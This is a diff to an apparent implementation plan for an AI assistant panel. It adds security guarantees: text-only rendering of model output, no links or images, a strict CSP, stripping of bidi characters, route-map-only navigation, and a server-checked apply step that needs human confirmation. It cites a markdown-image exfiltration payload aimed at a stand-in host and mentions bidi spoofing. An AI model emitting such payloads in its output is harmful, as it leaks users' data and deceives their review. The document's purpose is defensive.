@@ -719,6 +719,15 @@ def test_live_cli_round_trip():   # needs CELLQUANT_AI_LIVE=cli; skipped otherwi
   - `AssistantToggle` is a button labelled "Assistant" in `Header.svelte`, shown only when `assistantToggleVisible`.
   - `+layout.svelte` mounts `<AssistantPanel/>` beside `.app-main` inside `.app-shell` when `$panelOpen` and authReady. It also registers `Ctrl+Shift+A` (keydown on window, `preventDefault`) to toggle `panelOpen`.
 
+**Guarantees this task must keep (review batch B, adversarial (a)):**
+- Model output (`text.delta`), `proposal.title`, `reason` and every `from_value`/`to_value` are rendered as text nodes only. No `{@html}` anywhere in the AI components.
+- The safe-markdown subset never produces a link or an image and never auto-links. A markdown image such as `![](https://x/?d=...)` would be an exfiltration channel the moment it is fetched.
+- Keep a CSP with `img-src 'self' data:` and no remote `connect-src` beyond the engine.
+- Strip `Cc`/`Cf` characters from condition names shown in cards, so bidi tricks cannot spoof "what will change".
+- Navigate only to `proposal.navigate.screen`, looked up in the frontend's own route map; never to a URL or a string taken from model text.
+- Show proposals only from `proposal` events; never parse them out of text.
+- On `retract`, remove the current step's text. On `error` after partial text, decide explicitly whether to keep it (the engine does not retract partial text on a provider error).
+
 - [ ] **Step 1: Write failing tests** (vitest, jsdom):
 
 ```ts
@@ -772,6 +781,20 @@ test('Enter sends, Shift+Enter newlines, 4000-char limit', ...);
   - A stale result shows `"These settings changed after the suggestion. Apply anyway?"` with **Apply anyway**. `wrong_experiment` shows `"This suggestion was for a different experiment and can no longer be applied."`.
   - Every outcome is sent with `reportProposalOutcome`.
 - The quick actions in the panel are "Explain this screen" (feature `explain`) and "Where is…" (feature `navigate`, pre-filled text).
+
+**Guarantees this task must keep (review batch B, (c)).** The engine's `POST /ai/proposals/{id}/apply` (built with Task 5) is a gate the page must pass through; it is not a control point by itself.
+1. Every Apply click calls `/apply` first. The request carries:
+   - the live values read from the controls at that moment, not the snapshot taken at chat time;
+   - the `session_id` of the open experiment;
+   - one `current` entry per change (`param_id`, `condition`).
+2. Apply only the `changes` that `/apply` returns, never values from the streamed card or from the text.
+3. Handle the responses:
+   - 423: refuse and say the project is read-only.
+   - 409 with `stale`: ask "Apply anyway?", and resend with `force: true` only after the person confirms.
+   - 409 for another experiment: drop the card.
+4. Set values through each control's own setter, so range clamping and persistence run.
+5. Report the real outcome (`applied`, `failed` or `dismissed`) to `/outcome` afterwards. `/apply` logs only that the check passed.
+6. Never auto-apply on the stream event.
 
 - [ ] **Step 1: Write failing tests**
 
